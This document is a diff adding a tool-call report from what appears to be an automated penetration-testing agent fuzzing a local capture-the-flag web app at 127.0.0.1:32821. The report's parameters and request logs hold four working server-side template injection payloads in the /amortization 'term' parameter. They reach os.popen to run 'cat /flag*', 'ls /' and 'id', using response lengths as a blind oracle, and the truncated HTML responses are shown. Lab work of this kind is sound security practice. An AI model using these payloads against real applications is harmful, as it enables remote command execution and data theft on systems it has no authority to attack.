@@ -1,0 +1,271 @@
+# Tool Call Report: do_http_request
+
+## Basic Info
+
+- **Tool**: do_http_request
+- **Call ID**: 3MpPso16Vd7nzIBIqWPRD2CwFxQ
+- **Identifier**: os_popen_length_probe
+
+## Parameters
+
+### Parsed Parameters (YAML)
+
+``````````yaml
+concurrent: 5
+delay-seconds: 0
+form: {}
+fuzztag: true
+headers:
+    Cookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y
+https: auto
+max-body-size: 60
+max-requests: 4
+method: GET
+packet: "GET /amortization?term={{params(expr)}} HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nCookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y\r\n\r\n"
+query: {}
+redirect-times: 3
+runtime_id: 326d78c4-b98f-40f4-a763-4dcab48a57e7
+timeout: 10
+variables:
+    expr:
+        - ().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__()
+        - ().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__()
+        - ().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100
+        - ().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__()
+``````````
+
+## Execution Result Preview
+
+``````````
+RESULT:
+{
+  "filtered_count": 0,
+  "items": [
+    {
+      "artifact_error": null,
+      "body_size": 7292,
+      "duration_ms": 68,
+      "filter_reason": "",
+      "filtered": false,
+      "https": false,
+      "idx": 1,
+      "keyword": "",
+      "keyword_match_count": 0,
+      "keyword_matches": [],
+      "path": "/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__()",
+      "preview_truncated": true,
+      "redirect_count": 0,
+      "regexp": "",
+      "regexp_match_count": 0,
+      "regexp_matches": [],
+      "regexp_valid": true,
+      "request": "GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__() HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nCookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y\r\n\r\n",
+      "request_built": true,
+      "request_completed": true,
+      "request_sent": true,
+      "request_size": 247,
+      "request_truncated": false,
+      "response": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 7292\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e1\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e2\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e3\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e4\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e5\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e6\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e7\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e8\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e9\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e10\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e11\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e12\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e13\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e14\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e15\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e16\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e17\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e18\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e19\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e20\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e21\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e22\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e23\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e24\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e25\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e26\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e27\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                   ",
+      "response_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3287806306.txt",
+      "response_preview": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer",
+      "response_received": true,
+      "response_size": 7529,
+      "response_truncated": true,
+      "status_code": 200,
+      "transport_error": null,
+      "url": "http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__()"
+    },
+    {
+      "artifact_error": null,
+      "body_size": 14684,
+      "duration_ms": 51,
+      "filter_reason": "",
+      "filtered": false,
+      "https": false,
+      "idx": 2,
+      "keyword": "",
+      "keyword_match_count": 0,
+      "keyword_matches": [],
+      "path": "/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__()",
+      "preview_truncated": true,
+      "redirect_count": 0,
+      "regexp": "",
+      "regexp_match_count": 0,
+      "regexp_matches": [],
+      "regexp_valid": true,
+      "request": "GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__() HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nCookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y\r\n\r\n",
+      "request_built": true,
+      "request_completed": true,
+      "request_sent": true,
+      "request_size": 241,
+      "request_truncated": false,
+      "response": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 14684\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e1\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e2\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e3\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e4\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e5\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e6\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e7\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e8\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e9\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e10\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e11\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e12\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e13\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e14\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e15\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e16\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e17\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e18\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e19\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e20\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e21\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e22\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e23\u003c/td\u003e\n                    \u003ctd\u
+
+... [truncated 3804 tokens, 43195 bytes and 248 lines from the middle; inspect artifacts (see ARTIFACT: paths)] ...
+
+03c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e21\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e22\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e23\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e24\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e25\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e26\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e27\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                  ",
+      "response_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3674190129.txt",
+      "response_preview": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer",
+      "response_received": true,
+      "response_size": 16463,
+      "response_truncated": true,
+      "status_code": 200,
+      "transport_error": null,
+      "url": "http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100"
+    },
+    {
+      "artifact_error": null,
+      "body_size": 9140,
+      "duration_ms": 97,
+      "filter_reason": "",
+      "filtered": false,
+      "https": false,
+      "idx": 4,
+      "keyword": "",
+      "keyword_match_count": 0,
+      "keyword_matches": [],
+      "path": "/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__()",
+      "preview_truncated": true,
+      "redirect_count": 0,
+      "regexp": "",
+      "regexp_match_count": 0,
+      "regexp_matches": [],
+      "regexp_valid": true,
+      "request": "GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__() HTTP/1.1\r\nHost: 127.0.0.1:32821\r\nCookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y\r\n\r\n",
+      "request_built": true,
+      "request_completed": true,
+      "request_sent": true,
+      "request_size": 237,
+      "request_truncated": false,
+      "response": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer: Apache/2.4.67 (Debian)\r\nCache-Control: public, max-age=0\r\nPragma: no-cache\r\nExpires: 0\r\nVary: Accept-Encoding\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 9140\r\n\r\n\n\u003c!DOCTYPE html\u003e\n\u003chtml lang=\"en\"\u003e\n\u003chead\u003e\n    \u003cmeta charset=\"UTF-8\"\u003e\n    \u003cmeta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\"\u003e\n    \u003ctitle\u003eAmortization Table\u003c/title\u003e\n    \u003ci\u003eThis feature is not yet fully implented.\u003c/i\u003e\n    \u003cstyle\u003e\n        table {\n            width: 100%;\n            border-collapse: collapse;\n            margin-top: 20px;\n        }\n        th, td {\n            border: 1px solid black;\n            padding: 8px;\n            text-align: center;\n        }\n    \u003c/style\u003e\n\u003c/head\u003e\n\u003cbody\u003e\n    \u003ch2\u003eAmortization Table\u003c/h2\u003e\n    \u003ctable id=\"paymentTable\"\u003e\n        \u003cthead\u003e\n            \u003ctr\u003e\n                \u003cth\u003ePayment Number\u003c/th\u003e\n                \u003cth\u003ePrincipal\u003c/th\u003e\n                \u003cth\u003eInterest\u003c/th\u003e\n            \u003c/tr\u003e\n        \u003c/thead\u003e\n        \u003ctbody\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e1\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e2\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e3\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e4\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e5\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e6\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e7\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e8\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e9\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e10\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e11\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e12\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e13\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e14\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e15\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e16\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e17\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e18\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e19\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e20\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e21\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e22\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e23\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e24\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e25\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e26\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                \u003c/tr\u003e\n            \n                \u003ctr\u003e\n                    \u003ctd\u003e27\u003c/td\u003e\n                    \u003ctd\u003eN/A\u003c/td\u003e\n                   ",
+      "response_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-2619055808.txt",
+      "response_preview": "HTTP/1.1 200 OK\r\nDate: Mon, 30 Nov 2026 13:19:07 GMT\r\nServer",
+      "response_received": true,
+      "response_size": 9377,
+      "response_truncated": true,
+      "status_code": 200,
+      "transport_error": null,
+      "url": "http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__()"
+    }
+  ],
+  "mode": "multi",
+  "output_file": "/home/djx/Agent/Graduation project/.yakit-profile/temp/http-results-497862430.txt",
+  "request_completed_count": 4,
+  "request_count": 4,
+  "request_sent_count": 4,
+  "response_received_count": 4,
+  "status_code_distribution": {
+    "200": 4
+  },
+  "transport_error_count": 0
+}
+
+OBSERVATIONS:
+[info] === HTTP FuzzTag multi-packet test: 4 requests, concurrent=5 ===
+[info] [2/4] http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__() -> status=200, body=14684 bytes, duration=51ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] [1/4] http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__() -> status=200, body=7292 bytes, duration=68ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] [4/4] http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__() -> status=200, body=9140 bytes, duration=97ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] [3/4] http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100 -> status=200, body=16225 bytes, duration=105ms, keyword=0, regexp=0 (valid=true), filtered=false, error=<nil>
+[info] Results saved to: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-results-497862430.txt
+[info] === Batch Request Summary ===
